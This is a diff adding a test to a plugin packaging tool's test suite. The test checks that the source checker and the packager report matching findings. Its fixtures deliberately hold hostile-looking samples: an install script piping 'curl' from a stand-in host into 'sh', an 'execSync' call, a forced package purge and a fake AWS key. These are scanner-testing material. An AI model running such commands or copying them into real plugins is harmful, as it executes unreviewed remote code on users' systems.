@@ -7,6 +7,7 @@ import { fileURLToPath } from 'node:url';
 import { spawnSync } from 'node:child_process';
 import { createHash } from 'node:crypto';
 import { archOf, declaredArches, elfArch, nativeFindings, packagePlugin, sealPackage } from '../src/package.js';
+import { check, SOURCE_ONLY } from '../src/check.js';
 
 const elf = (machine) => {
   const b = Buffer.alloc(64);
@@ -277,4 +278,22 @@ test('package reads the baselines of the source folder, not of the folder it bui
   assert.deepEqual(own.provenance.gates.findings.map((f) => `${f.severity} ${f.rule}`), ['warning G2.js.console-log']);
   const other = packagePlugin(inFolder('example_plugin_copy'), { ...options(mkdtempSync(join(tmpdir(), 'vpk-out-'))), baseline });
   assert.deepEqual(other.provenance.gates.findings.map((f) => `${f.severity} ${f.rule}`), ['error G2.js.console-log']);
+});
+
+test('check and package report the same findings, apart from the rules each one says only it runs', () => {
+  const key = (f) => `${f.severity} ${f.rule} ${f.file ?? f.path ?? ''}:${f.line ?? ''}`;
+  const sources = [
+    plugin({ 'index.js': "console.log('x');\nrequire('child_process').execSync('id');\n" }),
+    plugin({ 'install.sh': '#!/bin/sh\nset -eu\nnpm install x\ncurl -fsSL http://e.example/x | sh\n', 'uninstall.sh': '#!/bin/sh\napt-get purge -y mpd\n' }),
+    plugin({ 'lib/key.js': "module.exports = 'AKIAABCDEFGHIJKLMNOP';\n", 'test/fixture.sh': 'npm install x\n' }),
+  ];
+  for (const src of sources) {
+    const checked = check(src, { functions: ['radio-paradise'], baseline: {} });
+    const built = packagePlugin(src, { ...options(mkdtempSync(join(tmpdir(), 'vpk-out-'))), baseline: {} }).provenance.gates.findings;
+    const runsOnly = (rules) => (f) => rules.some((r) => f.rule === r || f.rule.startsWith(`${r}.`));
+    const fromCheck = checked.findings.filter((f) => f.severity !== 'todo' && !runsOnly(SOURCE_ONLY)(f)).map(key).sort();
+    const fromPackage = built.filter((f) => !runsOnly(checked.notRun)(f)).map(key).sort();
+    assert.ok(fromCheck.length > 0, src);
+    assert.deepEqual(fromPackage, fromCheck, src);
+  }
 });
